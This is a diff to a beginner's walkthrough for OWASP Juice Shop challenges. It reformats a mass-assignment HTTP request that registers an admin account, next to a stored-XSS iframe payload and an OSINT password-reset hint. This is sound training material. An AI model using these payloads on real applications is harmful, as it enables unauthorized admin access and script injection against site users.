@@ -182,28 +182,32 @@ A beginner-friendly guide to solving every task in `JUICE-SHOP-TASKS.txt`. Each 
   * **What to do:** Authenticate with a Bearer token and send `<iframe src="javascript:alert(`xss`)">` directly to a stored API field without using the frontend UI.
   * **Why it works:** Backend APIs store unsanitized HTML that later renders in the browser when viewed.
 
-POST /api/Users/ HTTP/1.1
-Host: <TARGET_HOST>
-Content-Type: application/json
-Accept: application/json, text/plain, */*
-Content-Length: 348
-Connection: close
+- **Admin Registration**
+  - **Where to go:** `POST /api/Users/` API endpoint.
+  - **What to do:** Send a user registration request that includes `"role": "admin"` in the JSON payload:
+    ```http
+    POST /api/Users/ HTTP/1.1
+    Host: <TARGET_HOST>
+    Content-Type: application/json
+    Accept: application/json, text/plain, */*
+    Content-Length: 348
+    Connection: close
 
-{
-  "email": "admin1@juice-sh.op",
-  "password": "Password123!",
-  "passwordRepeat": "Password123!",
-  "role": "admin",
-  "securityQuestion": {
-    "id": 1,
-    "question": "Your eldest siblings middle name?",
-    "createdAt": "2020-01-01T00:00:00.000Z",
-    "updatedAt": "2020-01-01T00:00:00.000Z"
-  },
-  "securityAnswer": "test"
-}
+    {
+      "email": "admin1@juice-sh.op",
+      "password": "Password123!",
+      "passwordRepeat": "Password123!",
+      "role": "admin",
+      "securityQuestion": {
+        "id": 1,
+        "question": "Your eldest siblings middle name?",
+        "createdAt": "2020-01-01T00:00:00.000Z",
+        "updatedAt": "2020-01-01T00:00:00.000Z"
+      },
+      "securityAnswer": "test"
+    }
+    ```
   - **Why it works:** Mass assignment binds user-supplied fields like `role` directly to the database model during registration.
-
 * **Bjoern's Favorite Pet**
   * **Where to go:** OSINT/public sources and `/#/forgot-password`.
   * **What to do:** Find Bjoern's favorite pet from public info and submit it as the security question answer to reset his OWASP account password.
